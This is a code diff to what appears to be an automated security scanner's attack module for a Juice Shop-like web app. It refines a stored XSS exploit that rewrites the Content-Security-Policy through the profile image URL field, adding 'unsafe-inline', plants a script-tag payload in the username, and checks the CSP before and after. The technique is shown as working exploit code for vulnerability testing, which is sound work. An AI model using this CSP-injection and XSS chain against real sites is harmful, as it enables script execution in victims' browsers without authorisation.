@@ -316,22 +316,26 @@ class UsernameCspXss(AttackModule):
         if not token:
             return []
         headers = {"Authorization": f"Bearer {token}"}
-        # 1. Weaponize the CSP: profile image URL injects script-src 'unsafe-inline'.
-        # The endpoint runs multipart middleware — send the field form-encoded.
+        # Baseline CSP before weaponization (differential proof).
+        before = ctx.client.get(base + "/profile", headers=headers)
+        csp_before = (before.headers.get("Content-Security-Policy") or "") \
+            if before is not None else ""
+        # 1. Weaponize the CSP: profile image URL injects script-src
+        # 'unsafe-inline'. Try every transport the endpoint might parse
+        # (form / JSON / multipart) — upload middleware ignores some.
+        from .finishers3 import _post_field
         img = "/assets/public/images/uploads/default.svg; script-src 'unsafe-inline'"
-        r1 = ctx.client.post(base + "/profile/image/url",
-                             data={"imageUrl": img}, headers=headers)
-        # 2. Username carries the payload.
-        r2 = ctx.client.post(base + "/profile",
-                             data={"username": "<script>alert(`xss`)</script>"},
-                             headers=headers)
+        r1 = _post_field(ctx, base + "/profile/image/url", "imageUrl", img, headers)
+        # 2. Username carries the payload (same transport spread).
+        r2 = _post_field(ctx, base + "/profile", "username",
+                         "<script>alert(`xss`)</script>", headers)
         ok = (r1 is not None and 200 <= r1.status_code < 300
               and r2 is not None and 200 <= r2.status_code < 300)
         if ok:
             # Prove the CSP got rewritten.
             page = ctx.client.get(base + "/profile", headers=headers)
             csp = (page.headers.get("Content-Security-Policy") or "") if page else ""
-            if "unsafe-inline" in csp:
+            if "unsafe-inline" in csp and "unsafe-inline" not in csp_before:
                 return [Finding(
                     title="CSP bypass via profile image URL — username XSS now executes",
                     severity="high",
